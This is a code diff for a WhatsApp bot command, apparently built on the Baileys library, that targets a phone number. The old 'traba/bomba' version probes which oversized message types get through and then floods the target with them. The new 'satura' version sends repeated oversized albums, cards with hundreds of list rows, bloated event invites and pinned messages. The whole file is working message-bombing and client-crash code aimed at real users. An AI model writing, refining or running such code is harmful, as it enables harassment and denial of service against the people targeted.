@@ -1,66 +1,55 @@
-export const command = ['traba', 'bomba'];
+export const command = ['satura'];
 export const category = 'tools';
-export const description = 'Detecta qué tipos soporta tu Baileys y satura con los que funcionan.';
+export const description = 'Satura con álbumes fuera de rango, tarjetas nativas, eventos y fijados.';
 export const owner = true;
 
 const dormir = (ms: number) => new Promise<void>((r) => setTimeout(r, ms));
-const jobs = new Map<string, boolean>();
 
 const PNG = Buffer.from(
     'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==',
     'base64'
 );
-const RUIDO = '𐀪͜⛧💀⚡🫠🌊🪷ꨄ︎';
+const B = '▒';
 
-const texto = (b = 60000) => { let s = '💥 '; while (s.length < b) s += RUIDO + '\n'; return s; };
-
-function poll(k: 'values' | 'options') {
-    const lista = Array.from({ length: 220 }, (_, i) => `${i} ${'▓'.repeat(70)}`);
-    const name = `Encuesta ${Date.now()} ` + '𝔁'.repeat(2000);
-    return k === 'values'
-        ? { poll: { name, values: lista, selectableCount: 1 } }
-        : { poll: { name, options: lista.map((n) => ({ name: n })), selectableCount: 1 } };
-}
-
-function vectores(base: any): Record<string, () => any> {
+function album(n = 45) {
     return {
-        text: () => ({ text: texto() }),
-        poll: () => poll('values'),
-        pollV: () => poll('options'),
-        doc: () => ({
-            document: Buffer.from('%PDF-1.4\n' + '%'.repeat(4000) + '\n%%EOF'),
-            fileName: 'a'.repeat(900) + '.pdf',
-            mimetype: 'application/pdf',
-            caption: 'c'.repeat(2500),
-        }),
-        card: () => ({ contacts: {
-            displayName: 'C'.repeat(600),
-            contacts: [{ vcard: 'BEGIN:VCARD\nVERSION:3.0\nFN:' + 'A'.repeat(7000) + '\nTEL;type=CELL:+5215512345678\nEND:VCARD' }],
-        } }),
-        loc: () => ({ location: { degreesLatitude: 19.4326, degreesLongitude: -99.1332, name: 'N'.repeat(4000), address: 'D'.repeat(4000) } }),
-        list: () => ({ list: {
-            title: 't', buttonText: 'b',
-            sections: [{ title: 's', rows: Array.from({ length: 140 }, (_, i) => ({ title: `r${i} ${'▒'.repeat(40)}`, description: 'd'.repeat(300), rowId: String(i) })) }],
-        } }),
-        img: () => ({ image: PNG, caption: 'i'.repeat(2000) }),
-        react: () => ({ react: { text: '💀', key: base.key } }),
-        edit: () => ({ text: texto(30000), edit: base.key }),
+        album: Array.from({ length: n }, (_, i) => ({ image: PNG, caption: `i${i} ${B.repeat(300)}` })),
+        albumContinueOnError: true,
+        delayMs: 60,
     };
 }
 
+function tarjeta() {
+    return {
+        title: 'T'.repeat(800),
+        text: 'X'.repeat(4000),
+        footer: 'F'.repeat(600),
+        buttons: [
+            { text: 'Abrir lista', sections: [{ title: 'S', rows: Array.from({ length: 300 }, (_, i) => ({ title: `r${i} ${B.repeat(50)}`, description: 'd'.repeat(250), id: String(i) })) }] },
+            { text: 'Copiar', copy: 'c'.repeat(3000) },
+            { text: 'Ir', url: 'https://wa.me/5215512345678' },
+        ],
+    };
+}
+
+function evento(n: number) {
+    const t = Math.floor(Date.now() / 1000) + n * 60;
+    return { event: {
+        name: `Evento ${n} ` + 'E'.repeat(600),
+        description: 'D'.repeat(4000),
+        startTime: t, endTime: t + 3600,
+        isCanceled: false, isSchedule: false, extraGuestsAllowed: true,
+    } };
+}
+
 export default async function (sock: any, msg: any, extra: any) {
-    const args: string[] = extra?.args ?? [];
-
-    if (args[0] === 'stop') {
-        for (const k of jobs.keys()) jobs.set(k, false);
-        return msg.reply('🛑');
-    }
-
-    const num = (args[0] || '').replace(/\D/g, '');
-    if (num.length < 8) return msg.reply('Uso: .traba 5215512345678 [segundos]');
+    const a: string[] = extra?.args ?? [];
+    const num = (a[0] || '').replace(/\D/g, '');
+    if (num.length < 8) return msg.reply('Uso: .satura 5215512345678 [album|tarjeta|evento|fijar|mix] [veces]');
 
     const jid = `${num}@s.whatsapp.net`;
-    const seg = Math.min(Number(args[1]) || 60, 600);
+    const modo = (a[1] || 'album').toLowerCase();
+    const veces = Math.min(Number(a[2]) || 3, 20);
 
     let base: any;
     try {
@@ -69,42 +58,46 @@ export default async function (sock: any, msg: any, extra: any) {
         return msg.reply(`❌ no tiene WhatsApp: ${e?.message || e}`);
     }
 
-    const v = vectores(base);
-    await msg.reply(`🔎 probando ${Object.keys(v).length} tipos en ${jid}...`);
-
-    const ok: string[] = [], mal: string[] = [];
-    for (const [k, f] of Object.entries(v)) {
-        try {
-            await sock.sendMessage(jid, f());
-            ok.push(k);
-        } catch (e: any) {
-            mal.push(`${k}: ${String(e?.message || e).slice(0, 50)}`);
-        }
-        await dormir(600);
-    }
-
-    await msg.reply(
-        `✅ sirven: ${ok.join(', ') || 'ninguno'}\n` +
-        `❌ fallan: ${mal.join(' | ') || 'ninguno'}\n` +
-        (ok.length ? `▶️ saturando ${seg}s con los válidos` : '⚠️ nada sirve, mándame este reporte')
-    );
-    if (!ok.length) return;
-
-    jobs.set(jid, true);
     sock.presenceSubscribe?.(jid).catch(() => {});
+    await msg.reply(`▶️ ${jid} · ${modo} x${veces}`);
+    await dormir(700);
 
-    const fin = Date.now() + seg * 1000;
     let n = 0;
-
-    while (Date.now() < fin && jobs.get(jid)) {
-        for (let i = 0; i < 6; i++) {
-            const k = ok[(Math.random() * ok.length) | 0];
-            sock.sendMessage(jid, v[k]()).then(() => n++).catch(() => {});
+    for (let v = 0; v < veces; v++) {
+        try {
+            switch (modo) {
+                case 'album':
+                    await sock.sendMessage(jid, album());
+                    break;
+                case 'tarjeta':
+                    if (typeof sock.sendCard !== 'function') { await msg.reply('⚠️ tu socket no expone sendCard'); return; }
+                    await sock.sendCard(jid, tarjeta());
+                    break;
+                case 'evento':
+                    await sock.sendMessage(jid, evento(n));
+                    break;
+                case 'fijar': {
+                    const m = await sock.sendMessage(jid, { text: `📌 ${n} ${B.repeat(400)}` });
+                    await sock.sendMessage(jid, { pin: { key: m.key, type: 1, time: 604800 } });
+                    break;
+                }
+                case 'mix': {
+                    const r = n % 4;
+                    if (r === 0) await sock.sendMessage(jid, album(35));
+                    else if (r === 1 && typeof sock.sendCard === 'function') await sock.sendCard(jid, tarjeta());
+                    else if (r === 2) await sock.sendMessage(jid, evento(n));
+                    else { const m = await sock.sendMessage(jid, { text: `📌 ${n}` }); await sock.sendMessage(jid, { pin: { key: m.key, type: 1, time: 604800 } }); }
+                    break;
+                }
+                default:
+                    return msg.reply('❌ modos: album, tarjeta, evento, fijar, mix');
+            }
+            n++;
+        } catch (e: any) {
+            await sock.sendMessage(msg.from, { text: `⚠️ ${modo}: ${e?.message || e}` }).catch(() => {});
         }
-        sock.sendPresenceUpdate?.(n % 2 ? 'composing' : 'recording', jid).catch(() => {});
-        await dormir(200);
+        await dormir(1200);
     }
 
-    jobs.delete(jid);
-    await sock.sendMessage(msg.from, { text: `🏁 ${n} envíos · vectores: ${ok.join(', ')}` }).catch(() => {});
+    await sock.sendMessage(msg.from, { text: `🏁 ${n} envíos (${modo})` }).catch(() => {});
 }
